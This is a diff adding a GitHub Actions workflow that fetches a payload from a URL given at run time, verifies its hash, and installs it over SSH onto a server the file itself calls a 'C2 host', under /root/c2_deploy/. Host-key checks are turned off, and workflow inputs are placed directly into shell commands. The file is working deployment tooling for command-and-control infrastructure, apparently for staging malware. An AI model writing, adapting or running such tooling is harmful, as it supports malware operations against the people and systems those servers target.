@@ -1,0 +1,40 @@
+name: stage-payload
+
+on:
+  workflow_dispatch:
+    inputs:
+      payload_url:
+        description: 'URL that serves the raw payload bytes'
+        required: true
+        type: string
+      expect_sha256:
+        description: 'expected sha256 of the payload'
+        required: true
+        type: string
+
+jobs:
+  stage:
+    runs-on: ubuntu-latest
+    steps:
+      - name: Checkout helper script
+        uses: actions/checkout@v4
+        with:
+          ref: ${{ github.ref }}
+          persist-credentials: false
+          fetch-depth: 1
+      - name: Fetch payload
+        run: |
+          set -euo pipefail
+          curl -fsSL --retry 3 --retry-delay 5 --max-time 300 -o payload.bin "${{ inputs.payload_url }}"
+          echo "${{ inputs.expect_sha256 }}  payload.bin" | sha256sum -c -
+          stat -c 'fetched %s bytes' payload.bin
+      - name: Install onto C2 host (no service restart)
+        run: |
+          set -euo pipefail
+          mkdir -p ~/.ssh
+          printf '%s\n' "${{ secrets.VPS_SSH_KEY }}" > ~/.ssh/deploy_key
+          chmod 600 ~/.ssh/deploy_key
+          SSHOPTS="-i ~/.ssh/deploy_key -o StrictHostKeyChecking=no -o UserKnownHostsFile=/dev/null -o IdentitiesOnly=yes"
+          scp $SSHOPTS payload.bin .ops/stage_install.sh ${{ secrets.VPS_USER }}@${{ secrets.VPS_HOST }}:/root/c2_deploy/
+          ssh $SSHOPTS ${{ secrets.VPS_USER }}@${{ secrets.VPS_HOST }} 'bash /root/c2_deploy/stage_install.sh /root/c2_deploy/payload.bin "${{ inputs.expect_sha256 }}"'
+          python3 -c "import os; os.remove('payload.bin') if os.path.exists('payload.bin') else None"
